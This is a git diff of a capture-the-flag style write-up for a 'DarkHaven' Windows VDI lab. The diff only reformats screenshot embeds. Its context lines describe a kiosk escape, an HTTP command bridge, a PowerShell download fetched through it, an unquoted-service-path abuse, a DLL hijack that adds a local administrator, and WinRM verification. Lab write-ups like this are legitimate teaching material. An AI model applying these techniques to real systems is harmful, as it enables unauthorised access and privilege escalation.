@@ -58,11 +58,9 @@ PORT     STATE SERVICE
 
 `3389/tcp` (RDP) is our entry point into the VDI desktop, while `445/tcp` (SMB) has no accessible shares for `vdiuser`. `5985/tcp` (WinRM) gives us a direct remote management target once we escalate to an administrative account.
 
-<p align="center">
-  <img src="./images/01-nmap-recon.png" width="944" alt="Nmap output showing ports 80, 445, 3389, 5985, and 8443 open on 10.1.57.119">
-  <br>
-  <sub><i>Kali: the full-port sweep shows 3389/tcp as the route into the DarkHaven VDI desktop.</i></sub>
-</p>
+![Nmap output showing ports 80, 445, 3389, 5985, and 8443 open on 10.1.57.119](./screenshots/01-nmap-recon.png)
+
+*Kali: the full-port sweep shows 3389/tcp as the route into the DarkHaven VDI desktop.*
 
 ## 2. Foothold: Kiosk Escape and the HTTP Bridge (Flag 1)
 
@@ -91,11 +89,9 @@ KRB5_CONFIG=/tmp/nokrb5.conf xfreerdp3 -u vdiuser -p 'VDI@DH2024!' \
 
 The session lands in the DarkHaven Workspace HTA. The interface presents a fake file browser, a few fake applications, and an "Open Network Document" field that accepts UNC and local paths. Local drives are not mapped, and the RDS policy denies `\\tsclient\share`.
 
-<p align="center">
-  <img src="./images/02-kiosk-hta-lock.png" width="900" alt="DarkHaven Workspace HTA kiosk with the Open Network Document path field">
-  <br>
-  <sub><i>Guest: the HTA kiosk blocks local drive access and offers only its own document path field.</i></sub>
-</p>
+![DarkHaven Workspace HTA kiosk with the Open Network Document path field](./screenshots/02-kiosk-hta-lock.png)
+
+*Guest: the HTA kiosk blocks local drive access and offers only its own document path field.*
 
 ### Breaking out of the kiosk
 
@@ -115,11 +111,9 @@ C:\Windows\System32> echo %USERPROFILE%
 C:\Users\vdiuser
 </pre>
 
-<p align="center">
-  <img src="./images/03-printer-dialog-escape.png" width="1100" alt="Command prompt as vdiuser showing whoami, net use with no entries, and USERPROFILE">
-  <br>
-  <sub><i>Guest: the Print dialog address bar launches cmd.exe as vdiuser, while net use confirms there is no mapped drive to use for transfers.</i></sub>
-</p>
+![Command prompt as vdiuser showing whoami, net use with no entries, and USERPROFILE](./screenshots/03-printer-dialog-escape.png)
+
+*Guest: the Print dialog address bar launches cmd.exe as vdiuser, while net use confirms there is no mapped drive to use for transfers.*
 
 The RDS session also drops often. During the first attempts the desktop disconnected while commands were still running, which makes one-shot shell tricks frustrating. We need a channel that survives a disconnect, accepts commands from Kali, and returns output without relying on a mapped drive.
 
@@ -248,11 +242,9 @@ ec2amaz-0536lum\vdiuser
 &lt;FLAG_1_REDACTED&gt;
 </pre>
 
-<p align="center">
-  <img src="./images/04-http-bridge-flag1.png" width="1100" alt="HTTP bridge session on port 8080 returning the redacted Flag 1 from the target">
-  <br>
-  <sub><i>Kali: the bridge returns the redacted Flag 1 after the poller delivers output from the vdiuser session.</i></sub>
-</p>
+![HTTP bridge session on port 8080 returning the redacted Flag 1 from the target](./screenshots/04-http-bridge-flag1.png)
+
+*Kali: the bridge returns the redacted Flag 1 after the poller delivers output from the vdiuser session.*
 
 **Flag 1:** `<FLAG_1_REDACTED>`
 
@@ -610,11 +602,9 @@ bash loot/bridge.sh "powershell -NoP -c \"Invoke-WebRequest -UseBasicParsing htt
                0 Dir(s)   8,783,568,896 bytes free
 </pre>
 
-<p align="center">
-  <img src="./images/05-service-and-acl-enum.png" width="1200" alt="DH_KioskMonitor unquoted path, DarkhavenTools ACL showing Users can write, and DarkhavenHealthCheck task details">
-  <br>
-  <sub><i>Guest/Kali: the monitor service runs from an unquoted path, and the tools directory is writable by standard users.</i></sub>
-</p>
+![DH_KioskMonitor unquoted path, DarkhavenTools ACL showing Users can write, and DarkhavenHealthCheck task details](./screenshots/05-service-and-acl-enum.png)
+
+*Guest/Kali: the monitor service runs from an unquoted path, and the tools directory is writable by standard users.*
 
 Run the helper with the credential decoded from Panther. It writes its trace to `C:\Users\Public\svc_out.txt`, and the service restart launches `Darkhaven.exe` as `dh_admin`.
 
@@ -777,11 +767,9 @@ share/dhlog.dll: PE32+ executable for MS Windows 5.02 (DLL), x86-64, 19 sections
 
 `PE32+` is the 64-bit PE format (the plus sign is not cosmetic). The health-check binary's PE header says PE32 and Mono/.Net, but its strings import `LoadLibraryA` and the x64 DLL loaded successfully into the task process. Matching the process that calls `LoadLibraryA` matters for a plugin hijack; a 32-bit DLL will not load into a 64-bit process.
 
-<p align="center">
-  <img src="./images/06-x64-dll-hijack.png" width="1260" alt="Compiling the x64 dhlog.dll, confirming PE32+ x86-64, and the Administrator-context NetUserAdd success">
-  <br>
-  <sub><i>Kali: the x64 DLL is staged into C:\DarkhavenTools\logs and loaded by the Administrator-context task within 60 seconds.</i></sub>
-</p>
+![Compiling the x64 dhlog.dll, confirming PE32+ x86-64, and the Administrator-context NetUserAdd success](./screenshots/06-x64-dll-hijack.png)
+
+*Kali: the x64 DLL is staged into C:\DarkhavenTools\logs and loaded by the Administrator-context task within 60 seconds.*
 
 Stage the DLL as `vdiuser`, then re-run `svcdo.exe` so the service-launched batch copies it into `C:\DarkhavenTools\logs\dhlog.dll` as `dh_admin`.
 
@@ -900,11 +888,9 @@ WINRM                    10.1.57.119     5985   EC2AMAZ-0536LUM  Syntropy
 WINRM                    10.1.57.119     5985   EC2AMAZ-0536LUM  The command completed successfully.
 </pre>
 
-<p align="center">
-  <img src="./images/07-winrm-admin-proof.png" width="1400" alt="nxc winrm output confirming Syntropy is in Administrators on EC2AMAZ-0536LUM">
-  <br>
-  <sub><i>Kali: nxc confirms the new local admin over WinRM with (Pwn3d!) and lists Syntropy in Administrators.</i></sub>
-</p>
+![nxc winrm output confirming Syntropy is in Administrators on EC2AMAZ-0536LUM](./screenshots/07-winrm-admin-proof.png)
+
+*Kali: nxc confirms the new local admin over WinRM with (Pwn3d!) and lists Syntropy in Administrators.*
 
 > [!IMPORTANT]
 > The single quotes around the password and `-x` command are required on Kali. The password contains `!`, and the command contains `&`. Double quotes let the local shell expand or background parts of the command before `nxc` ever sees it. Keep both arguments single-quoted, and avoid pasting the command through a shell that performs history expansion inside single quotes.
